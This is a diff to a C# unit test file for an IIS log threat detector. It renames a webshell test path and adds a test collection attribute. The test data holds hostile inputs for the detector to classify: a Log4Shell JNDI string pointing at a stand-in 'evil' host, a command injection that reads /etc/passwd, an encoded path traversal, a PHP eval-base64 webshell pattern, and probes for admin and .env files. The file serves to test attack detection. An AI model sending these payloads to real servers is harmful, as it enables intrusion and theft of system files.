@@ -3,6 +3,7 @@ using IisLogs.Logs;
 
 namespace IisLogs.Tests;
 
+[Collection("Threat")]
 public class ThreatDetectorTests
 {
     private static LogEntry E(string stem, string query = "", string method = "GET", string ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120")
@@ -20,7 +21,7 @@ public class ThreatDetectorTests
     [InlineData("/%2e%2e%2f%2e%2e%2fwindows/win.ini", "", ThreatDetector.Traversal)]
     [InlineData("/cmd", "c=${jndi:ldap://evil/x}", ThreatDetector.CmdI)]            // Log4Shell
     [InlineData("/ping", "h=127.0.0.1;cat /etc/passwd", ThreatDetector.CmdI)]
-    [InlineData("/upload/x.php", "", ThreatDetector.Webshell)]
+    [InlineData("/upload/shell.php", "", ThreatDetector.Webshell)]
     [InlineData("/a", "run=eval(base64_decode($_POST[1]))", ThreatDetector.Webshell)]
     [InlineData("/phpmyadmin/index.php", "", ThreatDetector.Scanner)]
     [InlineData("/.env", "", ThreatDetector.Webshell)]
